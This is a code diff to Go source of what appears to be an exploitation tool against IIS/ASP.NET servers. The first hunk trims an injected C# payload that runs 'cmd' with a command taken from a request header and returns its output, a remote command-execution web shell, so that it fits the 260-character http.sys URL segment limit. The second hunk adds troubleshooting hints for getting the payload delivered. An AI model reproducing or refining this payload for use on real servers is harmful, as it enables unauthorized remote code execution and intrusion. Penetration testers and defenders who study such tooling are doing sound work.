@@ -570,8 +570,14 @@ func nemesBuildCSharpSegment(kind, marker, nonce, cmdHdr string) string {
 			"Response.End()%3B" + ls +
 			"%23warning%20CS_RUN_MARKER"
 	case "shell":
-		src := "Response.Write(System.Diagnostics.Process.Start(" +
-			"new%20System.Diagnostics.ProcessStartInfo(" + dq + "cmd" + dq + "," +
+		// DefaultWsdlHelpGenerator.aspx imports System.Diagnostics via its page
+		// directive, so Process / ProcessStartInfo are in scope without the full
+		// "System.Diagnostics." prefix. That saves ~36 chars, which is exactly
+		// what we need to fit the 260-char http.sys segment budget (the fully-
+		// qualified form landed at 296 runes with a realistic randomised header
+		// name — 36 over budget).
+		src := "Response.Write(Process.Start(" +
+			"new%20ProcessStartInfo(" + dq + "cmd" + dq + "," +
 			"Request.Headers%5B" + dq + cmdHdr + dq + "%5D)" +
 			"%7BRedirectStandardOutput=true,UseShellExecute=false%7D)" +
 			".StandardOutput.ReadToEnd())%3BResponse.End()%3B"
@@ -1454,6 +1460,11 @@ func nemesCurrentTarget() (int, int) {
 // nemesDiagnose turns a common failure into an actionable hint.
 func nemesDiagnose(status, body string) string {
 	switch {
+	case strings.Contains(status, "injection segment is") && strings.Contains(status, "> "):
+		// Our own payload builder bailed before sending (UrlSegmentMaxLength budget
+		// blown). Nothing to try remotely — the user should widen the budget or
+		// pick a lighter payload mode.
+		return "payload exceeded the 260-char http.sys segment budget before we even dispatched. If the target raised UrlSegmentMaxLength (registry), pass --nemesiis-max-segment <N> to match. Otherwise shorten --cmd or try a lighter --nemesiis-exec mode (shell is smaller than psi)."
 	case strings.Contains(body, "IpRestrictionModule"):
 		return "IP allowlist (IpRestrictionModule) blocked the request before ASP.NET, not a vulnerability signal. Send from an allowed network segment."
 	case strings.Contains(body, "RequestFilteringModule"):
